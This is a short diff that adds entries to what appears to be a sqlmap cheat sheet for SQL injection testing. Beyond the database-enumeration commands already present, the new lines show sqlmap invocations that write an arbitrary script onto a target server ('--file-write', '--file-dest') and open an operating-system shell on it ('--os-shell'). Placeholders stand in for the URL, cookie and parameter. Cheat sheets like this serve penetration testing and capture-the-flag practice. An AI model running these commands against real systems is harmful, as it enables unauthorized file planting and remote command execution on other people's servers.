@@ -49,3 +49,10 @@ sqlmap -r req.txt --batch --technique=BU --dbs
 
 # Test headers/cookies/User-Agent and OR-based payloads (slower, noisier)
 sqlmap -r req.txt --batch --level=
+```
+
+File Upload
+sqlmap -u "link" --data="parameter=value" --cookie="PHPSESSID=id" -p parameter --batch --file-write="script" --file-dest="dest"
+
+OS Shell
+sqlmap -u "link" --data="button" --cookie="PHPSESSID=id" -p search --batch --os-shell
